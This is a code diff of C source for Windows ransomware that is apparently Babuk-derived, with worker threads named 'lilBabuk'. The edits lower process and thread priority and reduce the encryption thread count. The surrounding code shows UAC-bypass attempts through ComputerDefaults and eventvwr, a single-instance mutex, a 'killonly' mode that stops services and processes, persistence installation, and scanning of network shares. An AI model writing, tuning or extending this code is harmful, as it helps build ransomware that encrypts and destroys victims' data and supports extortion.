@@ -915,7 +915,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
             if (CreateProcessW(0, c6, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s6, &p6)) { CloseHandle(p6.hThread); CloseHandle(p6.hProcess); } }
  { BOOL el = 0; for (int r = 0; r < 3 && !el; r++) { if (r) { STARTUPINFOW sA; ZeroMemory(&sA, sizeof(sA)); sA.cb = sizeof(sA); PROCESS_INFORMATION pA; WCHAR cA[64]; lstrcpyW(cA, L"cmd.exe /c ComputerDefaults"); if (CreateProcessW(0, cA, 0,0,0, CREATE_NO_WINDOW, 0,0, &sA, &pA)) { CloseHandle(pA.hThread); CloseHandle(pA.hProcess); } ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL); { STARTUPINFOW sB; ZeroMemory(&sB, sizeof(sB)); sB.cb = sizeof(sB); PROCESS_INFORMATION pB; WCHAR cB[32]; lstrcpyW(cB, L"eventvwr.exe"); if (CreateProcessW(0, cB, 0,0,0, CREATE_NO_WINDOW, 0,0, &sB, &pB)) { CloseHandle(pB.hThread); CloseHandle(pB.hProcess); } } } for (int w = 0; w < 16 && !el; w++) { Sleep(250); HANDLE s9 = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0); if (s9 != INVALID_HANDLE_VALUE) { PROCESSENTRY32W e9; e9.dwSize = sizeof(e9); if (Process32FirstW(s9, &e9)) do { if (!lstrcmpiW(e9.szExeFile, L"e_win.exe") && e9.th32ProcessID != GetCurrentProcessId()) { el = 1; break; } } while (Process32NextW(s9, &e9)); CloseHandle(s9); } } } if (el) ExitProcess(0); }
       }
-      { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), ABOVE_NORMAL_PRIORITY_CLASS); _def_excl(); _mk("EXCL");
+      { HANDLE hmx = OpenMutexA(MUTEX_ALL_ACCESS, 0, VERSION_MUTEX); if (!hmx) hmx = CreateMutexA(0, 0, VERSION_MUTEX); else ExitProcess(0); } _mk("MX"); SetPriorityClass(GetCurrentProcess(), NORMAL_PRIORITY_CLASS); _def_excl(); _mk("EXCL");
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (argz_option(na, av, L"killonly")) { _mem_initialize(); _stop_services(); _stop_processes(); _mk("PROC"); ExitProcess(0); }
       if (!_is_injected() && !argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); _mk("PERS"); }
@@ -955,7 +955,7 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
         DWORD dwNumberOfProcessors = lcSysInfo.dwNumberOfProcessors;
 
         WCHAR wd[MAX_PATH]; if (GetWindowsDirectoryW(wd, MAX_PATH)) g_io = _io_size(wd); if (g_io < 0x400000) g_io = 0x400000;
-        DWORD dwNumberOfThreads = dwNumberOfProcessors * 2;
+        DWORD dwNumberOfThreads = dwNumberOfProcessors;
         if (dwNumberOfThreads < 4) dwNumberOfThreads = 4;
         if (dwNumberOfThreads > 128) dwNumberOfThreads = 128;
         DWORD dwNumberOfThreadsDivideBy2 = dwNumberOfThreads / 2;
@@ -974,8 +974,8 @@ void entry() { { HANDLE h0 = CreateFileW(L"C:\\m1.txt", GENERIC_WRITE, 0, 0, CRE
             _memset((BYTE*)hF_Threads, 0, dwNumberOfThreadsDivideBy2 * sizeof(HANDLE));
 
             for (DWORD i = 0; i < dwNumberOfThreadsDivideBy2; i++) {
-                hP_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)1, 0, 0); SetThreadPriority(hP_Threads[i], THREAD_PRIORITY_ABOVE_NORMAL);
-                hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)(UINT_PTR)(i + 2), 0, 0); SetThreadPriority(hF_Threads[i], THREAD_PRIORITY_ABOVE_NORMAL);
+                hP_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)1, 0, 0); SetThreadPriority(hP_Threads[i], THREAD_PRIORITY_NORMAL);
+                hF_Threads[i] = CreateThread(0, 0, lilBabuk, (LPVOID)(UINT_PTR)(i + 2), 0, 0); SetThreadPriority(hF_Threads[i], THREAD_PRIORITY_NORMAL);
             }
 
             WCHAR* shares = argz_value(argc, argv, L"shares");
